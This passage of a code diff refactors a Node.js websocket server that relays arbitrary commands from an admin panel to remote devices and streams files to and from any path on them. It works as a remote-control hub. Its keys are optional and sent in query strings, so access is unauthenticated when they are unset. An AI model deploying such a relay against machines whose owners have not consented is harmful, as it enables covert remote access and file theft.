+  for (const a of admins) if (alive(a)) a.send(msg);
 }
 
-/* ---------------- REST ---------------- */
+function json(res, code, obj) {
+  res.writeHead(code, { 'Content-Type': 'application/json', 'Cache-Control': 'no-store' });
+  res.end(JSON.stringify(obj));
+}
 
-app.get('/api/devices', auth, (req, res) => res.json({ list: deviceList() }));
+/* ==================== HTTP ==================== */
 
-app.post('/api/kick/:id', auth, (req, res) => {
-  const d = devices.get(req.params.id);
-  if (d && d.ws) { try { d.ws.close(); } catch (_) {} }
-  res.json({ ok: true });
+const server = http.createServer((req, res) => {
+  const url = new URL(req.url, 'http://x');
+  const path = url.pathname;
+
+  if (path === '/healthz') {
+    res.writeHead(200, { 'Content-Type': 'text/plain' });
+    return res.end('ok');
+  }
+
+  if (path === '/') {
+    res.writeHead(200, { 'Content-Type': 'text/html; charset=utf-8', 'Cache-Control': 'no-store' });
+    return res.end(PAGE);
+  }
+
+  if (path === '/api/devices') {
+    if (!authOk(req, url)) return json(res, 401, { err: 'auth' });
+    return json(res, 200, { list: deviceList() });
+  }
+
+  if (path === '/api/dl') {
+    if (!authOk(req, url)) return json(res, 401, { err: 'auth' });
+    const d = devices.get(url.searchParams.get('id'));
+    if (!d || !d.online || !alive(d.ws)) return json(res, 404, { err: 'offline' });
+
+    const tid = nextTid();
+    const name = String(url.searchParams.get('name') || 'file.bin').replace(/["\\]/g, '_');
+
+    res.writeHead(200, {
+      'Content-Type': 'application/octet-stream',
+      'Content-Disposition': 'attachment; filename="' + name + '"',
+      'Cache-Control': 'no-store'
+    });
+
+    transfers.set(tid, { res, kind: 'dl' });
+    d.ws.send(JSON.stringify({
+      type: 'cmd', cmd: 'file_get', tid, path: url.searchParams.get('path')
+    }));
+    req.on('close', () => transfers.delete(tid));
+    return;
+  }
+
+  if (path === '/api/up' && req.method === 'POST') {
+    if (!authOk(req, url)) return json(res, 401, { err: 'auth' });
+    const d = devices.get(url.searchParams.get('id'));
+    if (!d || !d.online || !alive(d.ws)) return json(res, 404, { err: 'offline' });
+
+    const tid = nextTid();
+    transfers.set(tid, { res, kind: 'up' });
+
+    d.ws.send(JSON.stringify({
+      type: 'cmd', cmd: 'file_put', tid,
+      path: url.searchParams.get('path'),
+      name: url.searchParams.get('name'),
+      size: Number(req.headers['content-length'] || 0)
+    }));
+
+    req.on('data', c => { if (alive(d.ws)) d.ws.send(frame('U', tid, c)); });
+    req.on('end', () => {
+      if (alive(d.ws)) d.ws.send(JSON.stringify({ type: 'cmd', cmd: 'file_put_end', tid }));
+      else { const t = transfers.get(tid); if (t) { transfers.delete(tid); json(t.res, 410, { err: 'gone' }); } }
+    });
+    req.on('close', () => { if (!res.writableEnded) transfers.delete(tid); });
+    return;
+  }
+
+  res.writeHead(404, { 'Content-Type': 'text/plain' });
+  res.end('404');
 });
 
-app.post('/api/forget/:id', auth, (req, res) => {
-  const d = devices.get(req.params.id);
-  if (d && d.ws) { try { d.ws.close(); } catch (_) {} }
-  devices.delete(req.params.id);
-  pushDevices();
-  res.json({ ok: true });
-});
+/* ==================== WEBSOCKET ==================== */
 
-/* download: device -> server -> browser (streamed) */
-app.get('/api/dl', auth, (req, res) => {
-  const d = devices.get(req.query.id);
-  if (!d || !d.online || !d.ws) return res.status(404).json({ err: 'offline' });
-
-  const tid  = nextTid();
-  const name = String(req.query.name || 'file.bin').replace(/["\\]/g, '_');
-
-  res.setHeader('Content-Type', 'application/octet-stream');
-  res.setHeader('Content-Disposition', `attachment; filename="${name}"`);
-  res.setHeader('Cache-Control', 'no-store');
-  res.flushHeaders();
-
-  transfers.set(tid, { res, kind: 'dl', deviceId: d.id });
-  d.ws.send(JSON.stringify({ type: 'cmd', cmd: 'file_get', tid, path: req.query.path }));
-
-  const kill = () => { if (transfers.has(tid)) { transfers.delete(tid); try { res.end(); } catch (_) {} } };
-  req.on('close', kill);
-});
-
-/* upload: browser -> server -> device (streamed) */
-app.post('/api/up', auth, (req, res) => {
-  const d = devices.get(req.query.id);
-  if (!d || !d.online || !d.ws) return res.status(404).json({ err: 'offline' });
-
-  const tid = nextTid();
-  transfers.set(tid, { res, kind: 'up', deviceId: d.id });
-
-  d.ws.send(JSON.stringify({
-    type: 'cmd', cmd: 'file_put', tid,
-    path: req.query.path, name: req.query.name,
-    size: Number(req.headers['content-length'] || 0)
-  }));
-
-  req.on('data', chunk => {
-    const dev = devices.get(req.query.id);
-    if (dev && dev.ws && dev.ws.readyState === 1) dev.ws.send(frame('U', tid, chunk));
-  });
-
-  req.on('end', () => {
-    const dev = devices.get(req.query.id);
-    if (dev && dev.ws && dev.ws.readyState === 1) {
-      dev.ws.send(JSON.stringify({ type: 'cmd', cmd: 'file_put_end', tid }));
-    } else {
-      const t = transfers.get(tid);
-      if (t) { transfers.delete(tid); t.res.status(410).json({ err: 'gone' }); }
-    }
-  });
-
-  req.on('close', () => { if (!res.writableEnded) transfers.delete(tid); });
-});
-
-/* ---------------- websocket ---------------- */
+const wss = new WebSocketServer({ server, path: '/ws', maxPayload: 16 * 1024 * 1024 });
 
 wss.on('connection', (ws, req) => {
-  const u = new URL(req.url, 'http://x');
+  const url = new URL(req.url, 'http://x');
   ws.role = null;
-  ws.sub  = null;
+  ws.sub = null;
   ws.alive = true;
   ws.on('pong', () => { ws.alive = true; });
 
@@ -150,19 +730,13 @@ wss.on('connection', (ws, req) => {
     let m;
     try { m = JSON.parse(data.toString()); } catch (_) { return; }
 
-    switch (m.type) {
-      case 'hello':    return onHello(ws, m, u);
-      case 'ping':     return ws.readyState === 1 && ws.send('{"type":"pong"}');
-      case 'sub':      ws.sub = m.id; return;
-      case 'cmd':      return onCmd(ws, m);
-      case 'res':      return onRes(ws, m);
-      case 'file_meta':
-      case 'file_err':
-      case 'file_end':
-      case 'file_put_done':
-        return onFileMsg(m);
-      default: return;
-    }
+    if (m.type === 'hello') return onHello(ws, m, url);
+    if (m.type === 'ping') { if (alive(ws)) ws.send('{"type":"pong"}'); return; }
+    if (m.type === 'sub') { ws.sub = m.id; return; }
+    if (m.type === 'cmd') return onCmd(ws, m);
+    if (m.type === 'res') return onRes(ws, m);
+    if (m.type === 'file_meta' || m.type === 'file_err' ||
+        m.type === 'file_end' || m.type === 'file_put_done') return onFile(m);
   });
 
   ws.on('close', () => {
@@ -170,11 +744,8 @@ wss.on('connection', (ws, req) => {
     if (ws.role === 'device' && ws.deviceId) {
       const d = devices.get(ws.deviceId);
       if (d && d.ws === ws) {
-        d.online = false;
-        d.ws = null;
-        d.lastSeen = Date.now();
-        pushDevices();
-        pushStatus(d.id, false);
+        d.online = false; d.ws = null; d.lastSeen = Date.now();
+        pushDevices(); pushStatus(d.id, false);
       }
     }
   });
@@ -182,110 +753,85 @@ wss.on('connection', (ws, req) => {
   ws.on('error', () => {});
 });
 
-function onHello(ws, m, u) {
+function onHello(ws, m, url) {
   if (m.role === 'device') {
-    if (DEVICE_KEY && (u.searchParams.get('key') || '') !== DEVICE_KEY) {
-      ws.send('{"type":"denied"}');
+    if (DEVICE_KEY && (url.searchParams.get('key') || '') !== DEVICE_KEY) {
+      if (alive(ws)) ws.send('{"type":"denied"}');
       return ws.close();
     }
-    const id = String(m.id || '').slice(0, 64) || rnd();
+    const id = String(m.id || '').slice(0, 64) || crypto.randomBytes(8).toString('hex');
     const old = devices.get(id);
     if (old && old.ws && old.ws !== ws) { try { old.ws.close(); } catch (_) {} }
 
     ws.role = 'device';
     ws.deviceId = id;
-    devices.set(id, {
-      id,
-      info: m.info || {},
-      ws,
-      online: true,
-      lastSeen: Date.now()
-    });
-    ws.send(JSON.stringify({ type: 'welcome', id }));
-    pushDevices();
-    pushStatus(id, true);
+    devices.set(id, { id, info: m.info || {}, ws, online: true, lastSeen: Date.now() });
+    if (alive(ws)) ws.send(JSON.stringify({ type: 'welcome', id }));
+    pushDevices(); pushStatus(id, true);
     return;
   }
 
   if (m.role === 'admin') {
-    if (!authOk({ query: { key: m.key || u.searchParams.get('key') || '' }, headers: {} })) {
-      ws.send('{"type":"denied"}');
+    if (PANEL_KEY && (m.key || url.searchParams.get('key') || '') !== PANEL_KEY) {
+      if (alive(ws)) ws.send('{"type":"denied"}');
       return ws.close();
     }
     ws.role = 'admin';
     admins.add(ws);
-    ws.send(JSON.stringify({ type: 'devices', list: deviceList() }));
+    if (alive(ws)) ws.send(JSON.stringify({ type: 'devices', list: deviceList() }));
   }
 }
 
 function onCmd(ws, m) {
   if (ws.role !== 'admin') return;
   const d = devices.get(m.device);
-  if (!d || !d.online || !d.ws) {
-    ws.send(JSON.stringify({ type: 'res', id: m.id, ok: false, err: 'offline' }));
+  if (!d || !d.online || !alive(d.ws)) {
+    if (alive(ws)) ws.send(JSON.stringify({ type: 'res', id: m.id, ok: false, err: 'offline' }));
     return;
   }
   ws.sub = m.device;
-  d.ws.send(JSON.stringify({ type: 'cmd', id: m.id, cmd: m.cmd, ...m.args }));
+  d.ws.send(JSON.stringify({ type: 'cmd', id: m.id, cmd: m.cmd, ...(m.args || {}) }));
 }
 
 function onRes(ws, m) {
   if (ws.role !== 'device') return;
-  for (const a of admins) {
-    if (a.sub === ws.deviceId && a.readyState === 1) a.send(JSON.stringify(m));
-  }
+  const s = JSON.stringify(m);
+  for (const a of admins) if (a.sub === ws.deviceId && alive(a)) a.send(s);
 }
 
 function onBinary(ws, data) {
   if (ws.role === 'device') {
     const type = String.fromCharCode(data[0]);
-    const tid  = data.readUInt32BE(1);
-
+    const tid = data.readUInt32BE(1);
     if (type === 'F') {
       const t = transfers.get(tid);
       if (t && t.kind === 'dl') { try { t.res.write(data.subarray(5)); } catch (_) {} }
       return;
     }
-    const head = data.subarray(0, 5);
-    const body = data.subarray(5);
-    const out  = Buffer.concat([head, body]);
-    for (const a of admins) {
-      if (a.sub === ws.deviceId && a.readyState === 1) a.send(out);
-    }
+    for (const a of admins) if (a.sub === ws.deviceId && alive(a)) a.send(data);
     return;
   }
-
   if (ws.role === 'admin') {
     const d = devices.get(ws.sub);
-    if (d && d.ws && d.ws.readyState === 1) d.ws.send(data);
+    if (d && alive(d.ws)) d.ws.send(data);
   }
 }
 
-function onFileMsg(m) {
+function onFile(m) {
   const t = transfers.get(m.tid);
   if (!t) return;
-
   if (m.type === 'file_meta') {
     if (m.size) t.res.setHeader('Content-Length', m.size);
     return;
   }
-  if (m.type === 'file_err') {
-    transfers.delete(m.tid);
-    try { t.res.status(404).end('missing'); } catch (_) {}
-    return;
-  }
-  if (m.type === 'file_end') {
-    transfers.delete(m.tid);
-    try { t.res.end(); } catch (_) {}
-    return;
-  }
+  if (m.type === 'file_err') { transfers.delete(m.tid); try { t.res.end(); } catch (_) {} return; }
+  if (m.type === 'file_end') { transfers.delete(m.tid); try { t.res.end(); } catch (_) {} return; }
   if (m.type === 'file_put_done') {
     transfers.delete(m.tid);
-    try { t.res.json({ ok: !!m.ok }); } catch (_) {}
+    try { json(t.res, 200, { ok: !!m.ok }); } catch (_) {}
   }
 }
 
-/* keepalive sweep */
 setInterval(() => {
   const now = Date.now();
   for (const [id, d] of devices) {
@@ -298,4 +844,4 @@ setInterval(() => {
   }
 }, 30000);
 
-server.listen(PORT, () => console.log('listening on ' + PORT));
+server.listen(PORT, () => console.log('phcpw on ' + PORT));
